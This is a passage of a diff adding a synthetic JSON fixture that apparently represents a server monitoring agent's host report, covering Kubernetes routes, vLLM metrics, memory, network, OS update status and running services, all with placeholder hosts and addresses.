+     "where": "container web-a-workers-1"
+    }
+   ],
+   "skipped": [
+    {
+     "kind": "supervisor",
+     "where": "container other-workers",
+     "why": "down"
+    }
+   ],
+   "ts": 1766570395,
+   "v": 1
+  }
+ },
+ "fds": {
+  "max": 100,
+  "used": 10
+ },
+ "flux": [
+  {
+   "kind": "GitRepository",
+   "message": "i/o timeout",
+   "ready": true,
+   "reason": "Succeeded",
+   "where": "flux-system/other"
+  }
+ ],
+ "gpu_pci": [
+  {
+   "bus": "0000:41:00.0",
+   "dev": "20b5",
+   "drv": "nvidia"
+  }
+ ],
+ "hostname": "node.example.test",
+ "ips": [
+  "10.0.0.5"
+ ],
+ "is_vm": true,
+ "kube": {
+  "route_hosts": {
+   "blog-prod/blog": {
+    "h": [
+     "blog.example.test",
+     "a.blog.example.test"
+    ],
+    "n": 41
+   },
+   "ingress-nginx/ingress-nginx-controller": {
+    "h": [
+     "wrong.example.test"
+    ],
+    "n": 1
+   },
+   "kube-system/rancher-dashboard": {
+    "h": [
+     "rancher.example.test"
+    ],
+    "n": 1
+   },
+   "shop-dash-prod/dash-api": {
+    "h": [
+     "dash-api.example.test",
+     "dash-old.example.test"
+    ],
+    "n": 7
+   },
+   "shop-prod/api": {
+    "h": [
+     "api.example.test"
+    ],
+    "n": 1
+   },
+   "shop-prod/web": {
+    "h": [
+     "shop.example.test",
+     "www.shop.example.test"
+    ],
+    "n": 2
+   }
+  }
+ },
+ "kube_expiry": [
+  {
+   "expires": 1766570395,
+   "fp": "aa",
+   "ingress": false,
+   "kind": "secret-cert",
+   "note": "tls.crt",
+   "where": "default/old-ssl"
+  }
+ ],
+ "listen": [
+  {
+   "ip": "0.0.0.0",
+   "p": "tcp",
+   "port": 22,
+   "u": "root"
+  }
+ ],
+ "llm": [
+  {
+   "e2e": [
+    7.9,
+    21.4
+   ],
+   "engine": "vllm",
+   "gen_tps": 1840,
+   "kind": "container",
+   "kv": 97,
+   "model": "model-a",
+   "name": "vllm-qwen",
+   "ok": true,
+   "port": 8000,
+   "preempt": 4,
+   "prompt_tps": 9200,
+   "req_s": 2.4,
+   "running": 12,
+   "tpot": [
+    0.028,
+    0.041
+   ],
+   "ttft": [
+    0.31,
+    0.84
+   ],
+   "up": 86400,
+   "waiting": 0,
+   "win": 300
+  }
+ ],
+ "load": [
+  0.8,
+  1
+ ],
+ "local_ip": "10.0.0.6",
+ "majflt": 3.0,
+ "mem_cached": 0,
+ "mem_dirty": 0,
+ "mem_free": 0,
+ "mem_limits": [
+  {
+   "anon": 9932111872,
+   "cur": 42820823941,
+   "f10": 0,
+   "file": 32749125632,
+   "full": 0,
+   "kind": "pod",
+   "lim": 42949672960,
+   "mf": 0,
+   "name": "default/olap-0",
+   "rf": 0,
+   "some": 0,
+   "u": "5e1fa0c2"
+  }
+ ],
+ "mem_slab": 0,
+ "mem_total": 2,
+ "mem_used": 1,
+ "mem_writeback": 0,
+ "net_ifaces": [
+  {
+   "drops": 0,
+   "errs": 0,
+   "if": "eth0",
+   "phys": true,
+   "rx": 1.0,
+   "rx_total": 100,
+   "tx": 2.0,
+   "tx_total": 50
+  },
+  {
+   "drops": 0,
+   "errs": 0,
+   "if": "docker0",
+   "rx": 1.0,
+   "rx_total": 1000000000000,
+   "tx": 2.0,
+   "tx_total": 1000000000000
+  }
+ ],
+ "net_probe": {
+  "at": 1,
+  "big_kb": 100,
+  "big_n": 6,
+  "big_ok": 0,
+  "small_n": 6,
+  "small_ok": 6
+ },
+ "net_rx": 0,
+ "net_tx": 0.0,
+ "net_users": [
+  {
+   "kind": "container",
+   "name": "shop-app",
+   "rx": 1000,
+   "s": 3600,
+   "tx": 9000
+  }
+ ],
+ "oom_kill": 0.0,
+ "oom_total": 3,
+ "oom_victim": "php (pid 123)",
+ "os": "U",
+ "os_upd": {
+  "apt_ts": 1766483995,
+  "kernel": "6.8.0-45-generic",
+  "reboot": true,
+  "reboot_pkgs": [
+   "linux-image-6.8.0-47-generic"
+  ],
+  "reboot_ts": 1771922502,
+  "security": 0,
+  "ts": 1766570395,
+  "unatt": "on",
+  "unatt_ts": 1766483995,
+  "updates": 0
+ },
+ "pkgs": {
+  "h": "aaa",
+  "log": true,
+  "mgr": "dpkg",
+  "n": 3
+ },
+ "platform": "linux",
+ "proxy": "proxy.example:3128",
+ "psi": {
+  "cpu_some_10": 3.0,
+  "cpu_some_60": 2.5,
+  "io_full_60": 60,
+  "io_some_60": 65,
+  "mem_full_60": 0.1,
+  "mem_some_60": 0.4
+ },
+ "services": [
+  {
+   "kind": "qdrant",
+   "qdrant": {
+    "collections": [
+     {
+      "name": "catalog",
+      "optimizer_status": "ok",
+      "status": "green"
+     }
+    ],
+    "collections_total": 1,
+    "state": "ok",
+    "truncated": true
+   },
+   "source": "контейнер vector-a"
+  }
+ ],
+ "setup_versions": {
+  "vpn-setup": "0.1",
+  "vpnflow-setup": "0.1"
+ },
+ "sock_tcp": 0.0,
+ "sock_tcp_tw": 0.0,
+ "sock_udp": 0.0,
+ "sock_used": 0.0,
+ "swap_in": 0,
+ "swap_out": 0,
+ "swap_total": 0,
+ "swap_used": 0,
+ "tcp": {
+  "out": 1000.0,
+  "peers": [
+   {
+    "ip": "198.51.100.7",
+    "port": 443,
+    "proc": "caddy",
+    "retrans": 120
+   },
+   {
+    "ip": "203.0.113.9",
+    "retrans": 90
+   }
+  ],
+  "peers_total": 400,
+  "retrans": 180.0
+ },
+ "top_cpu": [
+  {
+   "comm": "php-fpm",
+   "cpu": 42.0,
+   "rss": 314572800
+  },
+  {
+   "comm": "php-fpm",
+   "cpu": 31.0,
+   "rss": 293601280
+  }
+ ],
+ "top_mem": [
+  {
+   "cmdline": "/opt/java/bin/java -Xmx8g org.gradle.launcher.daemon.bootstrap.GradleDaemon 8.10",
+   "comm": "java",
+   "kind": "container",
+   "owner": "runner-a-build",
+   "pid": 11,
+   "rss": 9663676416
+  },
+  {
+   "cmdline": "/opt/java/bin/java org.gradle.launcher.daemon.bootstrap.GradleDaemon 8.10",
+   "comm": "java",
+   "kind": "container",
+   "owner": "runner-b-build",
+   "pid": 12,
+   "rss": 8589934592
+  }
+ ],
+ "update_error": "signature mismatch",
+ "uptime_seconds": 100000,
+ "virt": "KVM",
+ "web_services": [
+  {
+   "kind": "Envoy",
+   "sites": [
+    "a.example.com",
+    "b.example.com"
+   ],
+   "source": "kubernetes"
+  },
+  {
+   "kind": "nginx",
+   "sites": [
+    "*.example.com",
+    "203.0.113.5"
+   ]
+  }
+ ],
+ "windows_services": {
+  "collected_at": 1766570395,
+  "complete": true,
+  "items": [
+   {
+    "display_name": "Changed 1",
+    "name": "Spooler",
+    "start_mode": "Auto",
+    "state": "Paused"
+   }
+  ]
+ }
+}
